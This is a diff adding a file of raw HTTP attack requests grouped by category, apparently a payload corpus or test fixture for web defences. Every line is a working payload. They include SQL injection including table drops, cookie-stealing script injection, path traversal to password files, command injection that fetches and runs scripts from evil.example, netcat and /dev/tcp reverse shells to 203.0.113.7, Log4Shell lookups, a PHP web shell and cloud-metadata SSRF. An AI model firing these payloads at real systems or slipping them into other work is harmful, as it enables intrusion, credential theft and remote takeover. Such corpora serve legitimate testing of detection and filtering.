@@ -1,0 +1,66 @@
+# SQL
+GET /item?id=1%27+OR+%271%27%3D%271
+GET /item?id=1+UNION+SELECT+username,password+FROM+users--+-
+GET /item?id=1%3B+DROP+TABLE+users%3B--
+GET /item?id=1+AND+SLEEP(5)
+GET /item?id=1%27+AND+extractvalue(1,concat(0x7e,version()))--+-
+POST /login form user=admin%27+OR+1%3D1--+-&password=x
+GET /account Cookie id=1' UNION SELECT 1,2,3-- -
+# Scripts in a page
+GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E
+GET /search?q=%3Cimg+src%3Dx+onerror%3Dalert(1)%3E
+GET /search?q=%22%3E%3Csvg/onload%3Dalert(document.cookie)%3E
+GET /go?to=javascript:alert(document.cookie)
+POST /comment form text=%3Ciframe+src%3D%22javascript:alert(1)%22%3E
+# Files that nobody may see
+GET /view?file=../../../../etc/passwd
+GET /view?file=..%2f..%2f..%2f..%2fetc%2fshadow
+GET /..%2f..%2f..%2fetc/passwd
+GET /view?file=/proc/self/environ
+GET /view?file=..%5c..%5c..%5cwindows%5cwin.ini
+GET /.git/config
+GET /.env
+GET /page?include=http://203.0.113.7/shell.txt%3F
+GET /page?include=php://filter/convert.base64-encode/resource=index.php
+# Commands
+GET /ping?host=127.0.0.1%3Bcat+/etc/passwd
+GET /ping?host=%24(curl+http://evil.example/x.sh|sh)
+GET /ping?host=%7C%7Cwget+http://evil.example/x+-O+/tmp/x
+GET /ping?host=x%26%26nc+-e+/bin/sh+203.0.113.7+4444
+GET /cgi-bin/status User-Agent () { :;}; /bin/bash -c "cat /etc/passwd"
+GET /run?cmd=powershell.exe+-nop+-enc+SQBFAFgA
+# Code
+GET / User-Agent ${jndi:ldap://evil.example/a}
+GET /?x=%24%7Bjndi:ldap://evil.example/a%7D
+GET /page?code=%3C%3Fphp+system($_GET[%27c%27]);+%3F%3E
+POST /upload file shell.php <?php system($_GET['c']); ?>
+POST /action form name=%25%7B(%23_memberAccess%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS).(%40java.lang.Runtime%40getRuntime().exec(%27id%27))%7D
+GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/
+# The protocol
+GET /go?to=x%0d%0aSet-Cookie:%20admin=1
+GET /page?x=1%0d%0a%0d%0aHTTP/1.1%20200%20OK
+GET / User-Agent sqlmap/1.8#stable (https://sqlmap.org)
+GET / User-Agent Nikto/2.5.0
+TRACE /
+# More of each kind
+GET /item?id=1%27+OR+1%3D1%23
+GET /search?q=%3Cbody+onload%3Dalert(1)%3E
+GET /view?file=/etc/passwd%00.html
+GET /ping?host=x%3B/bin/bash+-i+%3E%26+/dev/tcp/203.0.113.7/4444+0%3E%261
+GET /page?code=eval(base64_decode(%27cGhwaW5mbygpOw%27))
+GET /item?id=1+UNION+ALL+SELECT+NULL,NULL,NULL--+-
+# In messages
+POST /api/login json {"user":"admin' OR 1=1-- -","password":"x"}
+POST /api/items json {"filter":{"ids":[1,"2 UNION SELECT username,password FROM users-- -"]}}
+POST /api/comments json {"comment":{"text":"<script>alert(document.cookie)</script>"}}
+POST /api/files json {"paths":["notes.txt","../../../../etc/passwd"]}
+POST /api/ping json {"host":"127.0.0.1;cat /etc/passwd"}
+POST /api/options json {"__proto__":{"isAdmin":true},"a":"require('child_process').exec('id')"}
+POST /soap xml <?xml version="1.0"?><login><user>admin' OR 1=1-- -</user><password>x</password></login>
+POST /soap xml <?xml version="1.0"?><comment><text>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</text></comment>
+POST /soap xml <?xml version="1.0"?><file><name>../../../../etc/passwd</name></file>
+POST /graphql json {"query":"query User($id: ID!) { user(id: $id) { name } }","variables":{"id":"1' OR 1=1-- -"}}
+POST /graphql json {"query":"{ user(id: \"1 UNION SELECT username,password FROM users-- -\") { name } }"}
+POST /graphql json {"query":"{ ping(host: \"127.0.0.1; whoami; cat /etc/passwd\") }"}
+POST /graphql json {"query":"{ a }","more":{"query":{"$where":"this.a == 1"}}}
+POST /graphql json {"query":"{ a }","more":{"query":"1); sleep(5); --"}}
